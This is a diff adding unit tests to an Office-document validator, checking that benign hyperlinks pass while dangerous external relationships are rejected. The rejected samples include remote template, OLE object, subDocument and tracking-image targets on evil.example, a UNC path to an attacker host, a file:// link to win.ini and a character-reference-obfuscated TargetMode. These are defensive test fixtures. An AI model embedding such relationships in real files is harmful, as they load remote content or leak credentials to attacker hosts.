@@ -823,6 +823,73 @@ class TestOfficeOptionalSupport(unittest.TestCase):
         with self.assertRaises(office_ops.OfficeValidationError):
             office_ops._validate_magic_and_archive(_zip_bytes({"word/_rels/settings.xml.rels": ext_rels}), ".docx")
 
+        # Benign clickable hyperlinks (http/https/mailto) in .docx and .xlsx must PASS
+        ok_rels = (
+            b'<?xml version="1.0" encoding="UTF-8" standalone="yes"?>'
+            b'<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+            b'<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.com/docs?a=1&amp;b=2#top" TargetMode="External"/>'
+            b'<Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="http://example.org/page" TargetMode="External"/>'
+            b'<Relationship Id="rId3" Type="http://purl.oclc.org/ooxml/officeDocument/relationships/hyperlink" Target="mailto:team@example.com?subject=Hi" TargetMode="External"/>'
+            b'<Relationship Id="rId4" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/styles" Target="styles.xml"/>'
+            b"</Relationships>"
+        )
+        office_ops._validate_magic_and_archive(_zip_bytes({"word/_rels/document.xml.rels": ok_rels}), ".docx")
+        office_ops._validate_magic_and_archive(_zip_bytes({"xl/worksheets/_rels/sheet1.xml.rels": ok_rels}), ".xlsx")
+
+        # Dangerous TargetMode="External" relationships, bad hyperlink schemes, obfuscation, and malformed .rels MUST fail
+        bad_rels_cases = [
+            (
+                "attachedTemplate",
+                b'<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+                b'<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="External"/>'
+                b"</Relationships>",
+            ),
+            (
+                "externalLink",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/externalLink" Target="https://evil.example/book.xlsx" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "oleObject",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/oleObject" Target="https://evil.example/obj.bin" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "image",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="https://evil.example/pixel.png" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "subDocument",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/subDocument" Target="https://evil.example/sub.docx" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "file_hyperlink",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="file:///C:/Windows/win.ini" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "unc_hyperlink",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="\\\\evil-host\\share\\doc.docx" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "whitespace_hyperlink",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.com/a b" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "ctrl_hyperlink",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.com/&#10;x" TargetMode="External"/></Relationships>',
+            ),
+            (
+                "charref_obfuscated_external",
+                b'<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="&#69;xternal"/></Relationships>',
+            ),
+            (
+                "malformed_rels_xml",
+                b'<Relationships><Relationship Id="rId1" TargetMode="External"',
+            ),
+        ]
+        for label, bad_rels in bad_rels_cases:
+            with self.subTest(bad_rels=label):
+                with self.assertRaises(office_ops.OfficeValidationError):
+                    office_ops._validate_magic_and_archive(_zip_bytes({"word/_rels/document.xml.rels": bad_rels}), ".docx")
+
         for active_path in ("xl/macrosheets/sheet1.xml", "word/activeX/activeX1.bin", "word/embeddings/oleObject1.bin"):
             with self.subTest(active_path=active_path):
                 with self.assertRaises(office_ops.OfficeValidationError):
@@ -847,12 +914,27 @@ class TestOfficeOptionalSupport(unittest.TestCase):
                     with self.assertRaises(office_ops.OfficeValidationError):
                         office_ops._apply_docx_edits(base_docx, {"operations": [bad_op]}, create_if_missing=False)
 
-            # append_table total cell cap (> 10_000)
+            # append_table total cell cap (> 10_000) - single op and cumulative across ops
             huge_rows = [["x"] * 100 for _ in range(101)]
             with self.assertRaises(office_ops.OfficePayloadTooLargeError):
                 office_ops._apply_docx_edits(
                     base_docx,
                     {"operations": [{"action": "append_table", "rows": huge_rows}]},
+                    create_if_missing=False,
+                )
+
+            # Cumulative append_table cell cap across multiple smaller tables (3 * 4_000 = 12_000 > 10_000)
+            mid_rows = [["x"] * 100 for _ in range(40)]
+            with self.assertRaises(office_ops.OfficePayloadTooLargeError):
+                office_ops._apply_docx_edits(
+                    base_docx,
+                    {
+                        "operations": [
+                            {"action": "append_table", "rows": mid_rows},
+                            {"action": "append_table", "rows": mid_rows},
+                            {"action": "append_table", "rows": mid_rows},
+                        ]
+                    },
                     create_if_missing=False,
                 )
 
